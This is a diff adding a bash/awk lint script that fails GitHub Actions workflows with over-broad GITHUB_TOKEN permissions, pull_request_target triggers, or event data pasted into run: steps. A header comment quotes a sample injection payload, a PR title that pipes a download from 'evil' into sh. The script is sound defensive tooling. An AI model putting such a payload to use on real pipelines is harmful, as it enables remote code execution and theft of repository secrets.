@@ -1,0 +1,162 @@
+#!/usr/bin/env bash
+# workflow-permissions-fitness.sh -- FAIL on a workflow that gives GITHUB_TOKEN
+# more than it needs, or that lets event data become shell code.
+#
+# WHY. Every job gets a GITHUB_TOKEN. Unless the workflow says otherwise the
+# token carries the repository default, which on older repos is read+write for
+# everything; a compromised or malicious step (a hijacked action, a poisoned
+# dependency) then writes code, tags, packages. GitHub's hardening guide says
+# to grant the token least privilege, starting from `contents: read`;
+# OpenSSF Scorecard "Token-Permissions" checks the same (top-level read-only,
+# write only per job), and "Dangerous-Workflow" flags `pull_request_target`
+# that checks out PR code and `${{ github.event.* }}` pasted into `run:`
+# (the expression is expanded BEFORE the shell parses it, so a PR title of
+# `"; curl evil|sh #` is executed). See notes/fronts/security-workflow-permissions.md
+# in the production-skills repo.
+#
+# FAILS on:
+#   1. a workflow file with no top-level `permissions:`;
+#   2. `write-all`, anywhere, or any `write` scope at the top level (elevate
+#      per job, never for the whole workflow);
+#   3. a job with an elevated scope (`<scope>: write`) that no step of that job
+#      justifies: the table ALLOW below maps scope -> actions that need it
+#      (`id-token` -> an OIDC consumer, `attestations` -> the attest action,
+#      `packages` -> a registry login/push). A scope with no row (contents,
+#      pull-requests, issues, ...) is never allowed: extending the table is a
+#      reviewed edit of this file;
+#   4. `pull_request_target` as a trigger (it runs with write token + secrets
+#      in the base repo context; no vended workflow needs it);
+#   5. `${{ github.event.` or `${{ github.head_ref` inside a `run:` value or
+#      block (pass it through `env:` and quote "$VAR" instead).
+#
+# HONEST SCOPE: a line-oriented text pass over a 2-space-indented workflow, not
+# a YAML parse; flow-style (`{ ... }`) jobs or steps are not understood. It does
+# not look inside `actions/github-script` `script:` blocks, composite actions or
+# reusable workflows called by `uses:`. `permissions: read-all` is accepted
+# (read-only). A scan that finds no workflow file, or no job, FAILS.
+#
+#   workflow-permissions-fitness.sh              scan .github/workflows/*.y*ml
+#   workflow-permissions-fitness.sh dir [...]    scan *.y*ml under those dirs
+set -euo pipefail
+
+dirs=("$@")
+[[ ${#dirs[@]} -gt 0 ]] || dirs=(.github/workflows)
+
+files=()
+for d in "${dirs[@]}"; do
+  [[ -d "$d" ]] || continue
+  for f in "$d"/*.yaml "$d"/*.yml; do
+    [[ -f "$f" ]] && files+=("$f")
+  done
+done
+if [[ ${#files[@]} -eq 0 ]]; then
+  printf 'workflow-permissions-fitness: no workflow files under %s -- a scan of nothing is not a clean scan.\n' "${dirs[*]}" >&2
+  exit 1
+fi
+
+out=$(awk '
+  function bad(msg) { printf "PERMS %s:%d  %s\n", FILENAME, FNR, msg; nbad++ }
+  function reset(a) { split("", a) }
+  function allowed(scope, action) { return index(" " ALLOW[scope] " ", " " action " ") > 0 }
+  function flush_job(   s) {
+    if (job == "") return
+    njobs++
+    for (s in jelev)
+      if (!(s in ALLOW)) bad("job " job ": `" s ": write` has no row in the allowlist (never allowed here)")
+      else {
+        ok = 0
+        for (a in juses) if (allowed(s, a)) ok = 1
+        if (!ok) bad("job " job ": `" s ": write` but no step uses an action that needs it (" ALLOW[s] ")")
+      }
+    reset(jelev); reset(juses); job = ""
+  }
+  function endfile() {
+    flush_job()
+    if (!seen_top && FILENAME != "") { printf "PERMS %s:1  no top-level `permissions:` (the token falls back to the repo default)\n", FILENAME; nbad++ }
+  }
+  function perm_entry(scope, val, where) {
+    if (val == "write") {
+      if (where == "top") bad("top-level `" scope ": write` -- elevate per job, not for the whole workflow")
+      else jelev[scope] = 1
+    }
+  }
+  BEGIN {
+    ALLOW["id-token"]     = "actions/attest-build-provenance actions/attest aws-actions/configure-aws-credentials google-github-actions/auth azure/login"
+    ALLOW["attestations"] = "actions/attest-build-provenance actions/attest"
+    ALLOW["packages"]     = "docker/login-action docker/build-push-action"
+  }
+  FNR == 1 {
+    if (NR > 1) endfile()
+    nfiles++; seen_top = 0; injobs = 0; jind = 0; inrun = 0; inperm = 0; job = ""; reset(jelev); reset(juses)
+  }
+  /^[[:space:]]*$/ { next }
+  /^[[:space:]]*#/ { next }
+  {
+    ind = match($0, /[^ ]/) - 1
+    if (inrun) { if (ind > runind) { chk_inject($0); next } else inrun = 0 }
+    if (inperm) {
+      if (ind > permind) {
+        v = $0; sub(/[[:space:]]+#.*$/, "", v)
+        if (match(v, /^[[:space:]]*[A-Za-z-]+:[[:space:]]*[A-Za-z-]+[[:space:]]*$/)) {
+          k = v; sub(/^[[:space:]]*/, "", k); split(k, kv, /:[[:space:]]*/)
+          perm_entry(kv[1], kv[2], permwhere)
+        }
+        next
+      } else inperm = 0
+    }
+    nc = $0; sub(/[[:space:]]+#.*$/, "", nc)
+    if (nc ~ /pull_request_target/) bad("`pull_request_target` trigger (write token + secrets in the base context; never needed by a vended workflow)")
+    if (nc ~ /write-all/) bad("`write-all` grants every scope")
+    if (ind == 0 && nc ~ /^jobs:/) { flush_job(); injobs = 1; next }
+    if (ind == 0 && nc ~ /^permissions:/) {
+      seen_top = 1
+      val = nc; sub(/^permissions:[[:space:]]*/, "", val)
+      if (val == "") { inperm = 1; permind = 0; permwhere = "top" }
+      next
+    }
+    if (injobs) {
+      if (jind == 0 && ind > 0) jind = ind
+      if (ind == jind && nc ~ /^[[:space:]]+[A-Za-z0-9_-]+:[[:space:]]*$/) { flush_job(); job = nc; gsub(/[[:space:]:]/, "", job); next }
+      if (job != "" && ind == jind + 2 && nc ~ /^[[:space:]]+permissions:/) {
+        val = nc; sub(/^[[:space:]]+permissions:[[:space:]]*/, "", val)
+        if (val == "") { inperm = 1; permind = ind; permwhere = "job" }
+        next
+      }
+      if (nc ~ /^[[:space:]]*(-[[:space:]]+)?uses:/) {
+        u = nc; sub(/^[[:space:]]*(-[[:space:]]+)?uses:[[:space:]]*/, "", u); gsub(/["\047]/, "", u); sub(/@.*$/, "", u)
+        split(u, seg, "/"); if (job != "") juses[seg[1] "/" seg[2]] = 1
+        next
+      }
+    }
+    if (nc ~ /^[[:space:]]*(-[[:space:]]+)?run:/) {
+      r = $0; sub(/^[[:space:]]*(-[[:space:]]+)?run:[[:space:]]*/, "", r)
+      runind = ind + (($0 ~ /^[[:space:]]*-[[:space:]]+run:/) ? 2 : 0)
+      sub(/[[:space:]]+#.*$/, "", nc); rv = nc; sub(/^[[:space:]]*(-[[:space:]]+)?run:[[:space:]]*/, "", rv)
+      if (rv ~ /^[|>][-+0-9]*$/) inrun = 1
+      else chk_inject($0)
+    }
+  }
+  function chk_inject(l) {
+    if (l ~ /\$\{\{[[:space:]]*github\.(event\.|head_ref)/) bad("event data in `run:` (script injection): pass it via env: and quote \"$VAR\"")
+  }
+  END {
+    endfile()
+    printf "COUNT %d %d %d\n", nfiles + 0, njobs + 0, nbad + 0
+  }
+' ${files[@]+"${files[@]}"})
+
+count_line=$(printf '%s\n' "$out" | grep '^COUNT ' || true)
+nf=$(printf '%s' "$count_line" | cut -d' ' -f2)
+nj=$(printf '%s' "$count_line" | cut -d' ' -f3)
+bad=$(printf '%s' "$count_line" | cut -d' ' -f4)
+printf '%s\n' "$out" | grep -v '^COUNT ' >&2 || true
+
+if [[ -z "$nj" || "$nj" -eq 0 ]]; then
+  printf 'workflow-permissions-fitness: no job found in %d workflow file(s) -- a scan of nothing is not a clean scan.\n' "${#files[@]}" >&2
+  exit 1
+fi
+if [[ "$bad" -gt 0 ]]; then
+  printf 'workflow-permissions-fitness: FAIL -- %d finding(s) in %d workflow file(s).\n' "$bad" "$nf" >&2
+  exit 1
+fi
+printf 'workflow-permissions-fitness: clean -- %d job(s) in %d workflow file(s), least-privilege token, no event data in run:.\n' "$nj" "$nf"
